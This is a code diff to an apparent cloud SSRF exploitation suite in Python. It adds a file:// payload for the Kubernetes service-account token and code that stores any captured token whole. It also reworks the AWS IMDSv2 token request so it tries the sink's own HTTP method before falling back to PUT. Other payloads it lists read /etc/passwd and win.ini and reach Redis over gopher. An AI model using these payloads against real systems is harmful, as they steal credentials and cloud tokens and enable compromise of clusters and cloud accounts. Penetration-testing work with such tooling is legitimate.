@@ -197,6 +197,12 @@ class CloudSSRFSuite:
         if REGEX_WIN_INI.search(body):
             proof["lfi_evidence"] = "[extensions] win.ini entry discovered"
 
+        # Kubernetes ServiceAccount token via LFI
+        if "var/run/secrets/kubernetes.io/serviceaccount" in body or (body.strip().startswith("eyJ") and body.strip().count(".") == 2):
+            tok = body.strip()
+            if tok.startswith("eyJ") and tok.count(".") == 2:
+                proof["k8s_sa_token"] = tok
+
         return proof
 
     def run_vector_a_url_only(self) -> List[Dict]:
@@ -260,8 +266,9 @@ class CloudSSRFSuite:
                     "raw_excerpt": body[:500]
                 })
 
-        # 4. Local File Inclusion (LFI / Alternate Schemes)
+        # 4. Local File Inclusion (LFI / K8s SA Token / Alternate Schemes)
         lfi_payloads = [
+            "file:///var/run/secrets/kubernetes.io/serviceaccount/token",
             "file:///etc/passwd",
             "file:///c:/windows/win.ini",
             "gopher://127.0.0.1:6379/_INFO",
@@ -290,11 +297,13 @@ class CloudSSRFSuite:
         """
         findings = []
 
-        # 1. AWS IMDSv2 Handshake:
+        # 1. AWS IMDSv2 Handshake (retry both sink's configured HTTP method and PUT override):
         # Step 1: PUT /latest/api/token with X-aws-ec2-metadata-token-ttl-seconds: 21600
         token_endpoint = "http://169.254.169.254/latest/api/token"
         put_headers = {"X-aws-ec2-metadata-token-ttl-seconds": "21600"}
-        status, token_body, _ = self.dispatch_probe(token_endpoint, extra_headers=put_headers, http_method="PUT")
+        status, token_body, _ = self.dispatch_probe(token_endpoint, extra_headers=put_headers, http_method=self.method)
+        if not (status == 200 and token_body and len(token_body.strip()) > 10 and not token_body.lstrip().startswith("<")):
+            status, token_body, _ = self.dispatch_probe(token_endpoint, extra_headers=put_headers, http_method="PUT")
 
         if status == 200 and token_body and len(token_body.strip()) > 10:
             session_token = token_body.strip()
